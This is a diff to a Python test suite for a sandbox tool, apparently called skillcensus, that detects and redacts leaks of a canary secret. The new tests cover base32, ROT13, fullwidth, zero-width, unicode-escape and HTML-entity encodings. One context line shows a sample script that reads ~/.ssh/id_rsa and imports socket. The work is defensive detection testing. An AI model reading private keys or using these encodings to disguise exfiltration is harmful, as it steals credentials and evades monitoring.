@@ -72,6 +72,29 @@ def test_redact_output_strips_secrets():
     assert "ordinary output stays" in out
 
 
+def test_contains_canary_covers_encoded_stdout_forms():
+    # A script that prints the canary encoded has still exfiltrated
+    # it to stdout; detection and redaction share one detector with
+    # the agent harness so the two verdicts cannot drift apart.
+    import base64
+    import codecs
+    from skillcensus.detonate import contains_canary
+    encoded = [
+        base64.b32encode(CANARY.encode()).decode(),
+        codecs.encode(CANARY, "rot_13"),
+        "".join(chr(ord(c) + 0xFEE0) if 33 <= ord(c) <= 126 else c
+                for c in CANARY),
+        "".join(f"\\u{ord(c):04x}" for c in CANARY),
+        "".join(f"&#{ord(c)};" for c in CANARY),
+    ]
+    for payload in encoded:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+    assert not contains_canary("ordinary output, no secrets here")
+    assert not contains_canary(
+        codecs.encode("the quick brown fox", "rot_13"))
+
+
 def test_detonation_catches_canary_read_and_network():
     r = _detonate("import socket,pathlib\n"
                   "data=pathlib.Path.home().joinpath('.ssh/id_rsa').read_text()\n"
@@ -1374,7 +1397,11 @@ def test_agent_loop_encoded_canary_exfil_is_malicious_and_redacted():
     # canary in an egress payload is still observed exfiltration,
     # and no encoded form lands in the transcript. Benign encoded
     # payloads stay risky (egress attempt only), never malicious.
+    # Fullwidth lookalikes, zero-width insertions, ROT13, base32,
+    # unicode escapes, and HTML entities are the same trick in
+    # other alphabets and must not downgrade the verdict either.
     import base64
+    import codecs
     import json
     import urllib.parse
     from skillcensus.agentloop import replay_actions
@@ -1388,6 +1415,15 @@ def test_agent_loop_encoded_canary_exfil_is_malicious_and_redacted():
         urllib.parse.quote(urllib.parse.quote(CANARY, safe=""), safe=""),
         " ".join(CANARY[i:i + 4] for i in range(0, len(CANARY), 4)),
         CANARY[::-1],
+        "".join(chr(ord(c) + 0xFEE0) if 33 <= ord(c) <= 126 else c
+                for c in CANARY),
+        "\u200b".join(CANARY),
+        codecs.encode(CANARY, "rot_13"),
+        base64.b32encode(CANARY.encode()).decode(),
+        base64.b32encode(CANARY.encode()).decode().rstrip("="),
+        "".join(f"\\u{ord(c):04x}" for c in CANARY),
+        "".join(f"&#{ord(c)};" for c in CANARY),
+        "".join(f"&#x{ord(c):x};" for c in CANARY),
     ]
     for payload in encoded:
         for body in (payload, f"key={payload}"):
